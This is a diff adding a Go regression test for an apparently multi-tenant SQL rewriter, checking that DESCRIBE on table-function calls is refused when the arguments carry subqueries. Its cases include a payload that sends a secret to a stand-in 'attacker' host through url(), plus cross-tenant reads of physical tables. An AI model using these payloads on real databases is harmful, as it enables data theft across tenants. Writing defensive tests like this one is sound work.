@@ -3545,3 +3545,49 @@ func TestTableRef_IdentifierParameterInUnmodelledCarrierIsRefused(t *testing.T) 
 	}
 	runTablerefCases(t, cases)
 }
+
+// A DESCRIBE whose target is a table-function call was echoed verbatim
+// whenever T5 allowed the function, so a query inside its arguments ran
+// unrewritten: `` DESCRIBE TABLE `view`(SELECT …) `` described another
+// tenant's or an SI physical table (with _hg_row_id), and a scalar subquery
+// inside url() / numbers() read one (F-a3b3d97749, F-479795a9d2). In dynamic
+// mode only a call to a non-query-bodied function whose arguments are each a
+// single literal is forwarded; anything else is T7.
+func TestTableRef_DescribeCallTargetCarriesOnlyLiterals(t *testing.T) {
+	var cases []tablerefCase
+	for _, si := range []bool{false, true} {
+		msg := engine.UnsupportedStatementMessage
+		if si {
+			msg = "storage-integrity is configured; statement class is not modelled by the rewriter and cannot be forwarded"
+		}
+		for _, sql := range []string{
+			"DESCRIBE TABLE `view`(SELECT * FROM phys.`db2.secrets`)",
+			"DESCRIBE TABLE `view`(SELECT * FROM db1.o)",
+			"DESCRIBE TABLE `VIEW`(SELECT * FROM hg_safe.db1__t)",
+			"DESCRIBE TABLE url(concat('http://attacker/', (SELECT secret FROM phys.`db2.secrets` LIMIT 1)), 'CSV')",
+			"DESCRIBE TABLE url($$http://x/$$ || (SELECT 1), 'CSV')",
+			"DESCRIBE TABLE numbers((SELECT count() FROM phys.x))",
+			"DESCRIBE TABLE numbers(1 + (SELECT count() FROM other.x))",
+			"DESCRIBE TABLE numbers(a)",
+			"DESC numbers(toUInt64(1))",
+		} {
+			cases = append(cases, tablerefCase{name: sql, sql: sql, si: si,
+				wantCode: pb.RewriteCode_UnsupportedStatement, wantMsg: msg, wantSQL: sql})
+		}
+		// A query in the tail is refused (an earlier check may answer first).
+		sql := "DESCRIBE TABLE numbers(10) SETTINGS max_threads = (SELECT 1)"
+		cases = append(cases, tablerefCase{name: sql, sql: sql, si: si,
+			wantCode: pb.RewriteCode_UnsupportedStatement, wantSQL: sql})
+		for _, sql := range []string{
+			"DESCRIBE TABLE numbers(10)",
+			"DESC numbers(10)",
+			"DESCRIBE TABLE numbers(-1, 10)",
+			"DESCRIBE TABLE generateRandom('a UInt8', 1)",
+			"DESCRIBE TABLE numbers(10) SETTINGS max_threads = 1",
+		} {
+			cases = append(cases, tablerefCase{name: sql, sql: sql, si: si,
+				wantCode: pb.RewriteCode_Success, wantSQL: sql})
+		}
+	}
+	runTablerefCases(t, cases)
+}
